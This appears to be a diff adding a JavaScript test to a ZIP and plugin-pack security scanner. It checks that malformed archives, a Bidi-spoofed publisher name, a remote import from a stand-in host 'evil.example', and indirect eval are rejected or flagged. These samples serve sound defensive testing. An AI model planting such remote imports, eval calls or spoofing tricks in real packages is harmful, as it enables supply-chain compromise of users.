@@ -331,4 +331,71 @@ describe('ZIP 安全解析与 Weftale 四档包取证', () => {
     });
     assert.throws(() => inspectWeftaleZip(crossNsBundle), err => err.code === 'PACK_INVALID');
   });
+
+  it('安全向 Medium: 拒绝 LFH/CDH 失配、区段重叠、Unicode NFC 撞车、Bidi 发布者名并标记间接动态执行', () => {
+    // 1. LFH 与 CDH 文件名不一致
+    const badNameZip = buildCustomZip([{ path: 'data/a.json', bytes: '{}' }]);
+    const lfhNamePos = 30;
+    const tamperedName = new Uint8Array(badNameZip);
+    tamperedName[lfhNamePos + 5] = 'b'.charCodeAt(0);
+    assert.throws(() => readAllZipFiles(tamperedName), err => err.code === 'ZIP_INVALID' && /文件名不一致/.test(err.message));
+
+    // 2. LFH 与 CDH 元数据（大小）不一致
+    const badMetaZip = new Uint8Array(badNameZip);
+    new DataView(badMetaZip.buffer).setUint32(22, 999, true);
+    assert.throws(() => readAllZipFiles(badMetaZip), err => err.code === 'ZIP_INVALID' && /元数据不一致/.test(err.message));
+
+    // 3. 条目字节区段重叠（两个 CDH 指向同一 LFH 或重叠偏移）
+    const overlapZip = buildCustomZip([
+      { path: 'data/a.json', bytes: '{"x":1}' },
+      { path: 'data/b.json', bytes: '{"x":2}', localOffset: 0 },
+    ]);
+    assert.throws(() => readAllZipFiles(overlapZip), err => err.code === 'ZIP_INVALID');
+
+    // 4. Unicode NFC 与 NFD 路径冲突
+    const nfcNfdZip = buildCustomZip([
+      { path: 'data/caf\u00e9.json', bytes: '{}' },
+      { path: 'data/cafe\u0301.json', bytes: '{}' },
+    ]);
+    assert.throws(() => readAllZipFiles(nfcNfdZip), err => err.code === 'ZIP_INVALID' && /Unicode NFC/.test(err.message));
+
+    // 5. Bidi 控制符发布者名拒止 & 静态远程 import 拒止 & 间接 eval / 非常量动态 import 标记
+    const { privateKey } = generateKeyPairSync('ml-dsa-65');
+    const bidiPack = buildPackZip({
+      manifest: {
+        format: 1, id: 'paper.bidi-test', version: '1.0.0', name: 'Normal', publisher: 'Good\u202eEvil',
+        kind: 'datapack', ir: 'adv@1', targets: [], caps: [], registers: [],
+        writes: { hooks: [], intercepts: [], isolateProvides: [] },
+      },
+      extraFiles: { 'data/a.json': '{}' },
+    });
+    assert.throws(() => inspectWeftaleZip(bidiPack), err => err.code === 'PACK_POLICY_REJECTED');
+
+    const staticRemoteImport = buildPackZip({
+      signWithKey: privateKey,
+      manifest: {
+        format: 1, id: 'paper.remote-import', version: '1.0.0', name: 'Remote', publisher: 'Paper',
+        kind: 'plugin', entry: 'code/index.mjs', persistence: 'none',
+        targets: ['stage@1'], caps: [], budget: { archiveBytes: 1024 * 1024 }, registers: [],
+        writes: { hooks: [], intercepts: [], isolateProvides: [], invokes: [] },
+      },
+      extraFiles: { 'code/index.mjs': 'import x from "https://evil.example/a.mjs"; export default x;' },
+    });
+    assert.throws(() => inspectWeftaleZip(staticRemoteImport, { environments: ['browser'] }), err => err.code === 'PACK_POLICY_REJECTED');
+
+    const indirectDynamic = buildPackZip({
+      signWithKey: privateKey,
+      manifest: {
+        format: 1, id: 'paper.indirect-eval', version: '1.0.0', name: 'Dyn', publisher: 'Paper',
+        kind: 'plugin', entry: 'code/index.mjs', persistence: 'none',
+        targets: ['stage@1'], caps: [], budget: { archiveBytes: 1024 * 1024 }, registers: [],
+        writes: { hooks: [], intercepts: [], isolateProvides: [], invokes: [] },
+      },
+      extraFiles: { 'code/index.mjs': 'export function f(p){ const g = (0, eval)("1"); return import(p); }' },
+    });
+    const dynRes = inspectWeftaleZip(indirectDynamic, { environments: ['browser'] });
+    const codes = dynRes.codeFindings.map(f => f.code);
+    assert.ok(codes.includes('DYNAMIC_CODE_SYNTAX'));
+    assert.ok(codes.includes('DYNAMIC_IMPORT_SYNTAX'));
+  });
 });
